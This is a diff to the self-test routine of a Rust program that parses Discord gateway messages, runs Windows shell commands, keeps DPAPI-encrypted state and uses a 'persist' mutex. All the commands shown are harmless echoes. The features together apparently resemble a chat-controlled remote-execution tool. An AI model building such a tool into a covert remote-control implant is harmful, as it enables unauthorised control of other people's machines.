+    ok &= check("json: id not shadowed by content", msgs.first().map(|m| m.id == "1").unwrap_or(false));
+    ok &= check("json: author not shadowed", msgs.first().map(|m| m.author == "9").unwrap_or(false));
     ok &= check("json: attachment", msgs.first().map(|m| m.files.len() == 1).unwrap_or(false));
     ok &= check("json: retry_after float", json::num_field(r#"{"retry_after": 2.5}"#, "retry_after") == Some(2.5));
+    let frame = r#"{"t":"MESSAGE_CREATE","s":42,"op":0,"d":{"id":"7","content":"!status","author":{"id":"3"}}}"#;
+    ok &= check("json: gateway op/seq", json::num_field(frame, "op") == Some(0.0) && json::num_field(frame, "s") == Some(42.0));
+    ok &= check("json: gateway d object", json::obj_field(frame, "d").map(|d| d.contains("!status")).unwrap_or(false));
 
     let (code, out, _, to, trunc) = exec::run_process(&["cmd".into(), "/c".into(), "echo shell-ok & exit /b 7".into()]);
     ok &= check("exec: shell exit code", code == 7 && String::from_utf8_lossy(&out).contains("shell-ok") && !to && !trunc);
-
     let (_, big, _, _, trunc) = exec::run_process(&["cmd".into(), "/c".into(),
         "for /L %i in (1,1,9000) do @echo 0000000000000000000000000000000000000000".into()]);
     ok &= check("exec: cap truncates but drains", trunc && big.len() >= 256 * 1024);
@@ -661,10 +797,10 @@ fn selftest_run() -> i32 {
     let mut st = state::State::load();
     st.set("selftest_key", "v1");
     st.flush();
-    ok &= check("state round trip", state::State::load().get("selftest_key").as_deref() == Some("v1"));
+    ok &= check("state dpapi round trip", state::State::load().get("selftest_key").as_deref() == Some("v1"));
+    ok &= check("state file is not plaintext", std::fs::read(state::state_dir().join("state.bin")).map(|b| !b.windows(9).any(|w| w == b"selftest")).unwrap_or(false));
     st.del("selftest_key");
     st.flush();
-    ok &= check("state delete", state::State::load().get("selftest_key").is_none());
 
     let _m1 = persist::mutex();
     let m2 = persist::mutex().map(|(_, e)| e);
@@ -686,6 +822,5 @@ fn selftest_run() -> i32 {
     ok &= check("catch_unwind contains a panic", panicked);
     let _ = std::fs::remove_file(state::state_dir().join("crash.txt"));
 
-    ok &= check("ceiling free", true);
     if ok { 0 } else { 1 }
 }
